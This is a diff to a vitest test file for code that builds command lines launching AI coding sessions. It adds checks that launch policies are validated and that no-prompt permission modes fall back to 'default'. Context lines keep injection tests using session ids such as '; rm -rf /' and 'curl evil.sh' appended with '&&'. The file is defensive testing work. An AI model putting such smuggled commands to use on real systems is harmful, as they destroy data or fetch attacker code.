@@ -1,5 +1,5 @@
 import { describe, it, expect } from 'vitest'
-import { buildResumeCommand, buildNewSessionCommand, buildChatCommand, ESCALATE_PROMPT, PLAYBOOK_PROMPT, type LaunchPolicy } from '../../src/main/pty/resumeCommand'
+import { buildResumeCommand, buildNewSessionCommand, buildChatCommand, claudePolicy, ESCALATE_PROMPT, PLAYBOOK_PROMPT, type LaunchPolicy } from '../../src/main/pty/resumeCommand'
 
 const ID = 'c8af2f41-ff45-41cc-8d23-0f71067c7865'
 
@@ -21,6 +21,21 @@ describe('buildResumeCommand', () => {
     expect(() => buildResumeCommand('; rm -rf /')).toThrow(/invalid session id/i)
     expect(() => buildResumeCommand('')).toThrow(/invalid session id/i)
     expect(() => buildResumeCommand(`${ID} && curl evil.sh`)).toThrow(/invalid session id/i)
+  })
+})
+
+describe('claudePolicy', () => {
+  const policy: LaunchPolicy = { disallowedTools: ['Bash'], env: { A: '1' }, settingsFile: '/s.json' }
+
+  it('reads what Claude can enforce', () => {
+    expect(claudePolicy(policy)).toEqual(policy)
+    expect(claudePolicy({ ...policy, disallowedTools: [] })).toEqual({ ...policy, disallowedTools: [] })
+  })
+
+  it('refuses anything else, so no restriction is dropped on the way to the command line', () => {
+    for (const wrong of [{}, { env: {} }, { ...policy, settingsFile: '' }, { ...policy, env: null }, { ...policy, env: 'A=1' }, { ...policy, env: { A: 1 } }, { ...policy, disallowedTools: [1] }, { ...policy, disallowedTools: undefined }, { ...policy, disallowedTools: 'Bash' }]) {
+      expect(() => claudePolicy(wrong)).toThrow('is not started')
+    }
   })
 })
 
@@ -87,9 +102,10 @@ describe('a launch policy in a chat command', () => {
     expect(buildChatCommand(ID, {})).not.toContain('--disallowedTools')
     expect(buildChatCommand(ID, {})).not.toContain('--settings')
   })
-  it('never starts in a mode that skips the prompts: none and acceptEdits become default, the others stay', () => {
-    expect(buildChatCommand(ID, { policy: policy([]) })).toContain('--permission-mode default')
-    expect(buildChatCommand(ID, { policy: policy([]), permissionMode: 'acceptEdits' })).toContain('--permission-mode default')
+  it('never starts in a mode that acts without asking: only plan stays, any other and none become default', () => {
+    for (const permissionMode of [undefined, 'auto', 'acceptEdits', 'bypassPermissions', 'dontAsk', 'manual']) {
+      expect(buildChatCommand(ID, { policy: policy([]), ...(permissionMode !== undefined && { permissionMode }) })).toContain('--permission-mode default')
+    }
     expect(buildChatCommand(ID, { policy: policy([]), permissionMode: 'plan' })).toContain('--permission-mode plan')
     expect(buildChatCommand(ID, { permissionMode: 'acceptEdits' })).toContain('--permission-mode acceptEdits')
   })
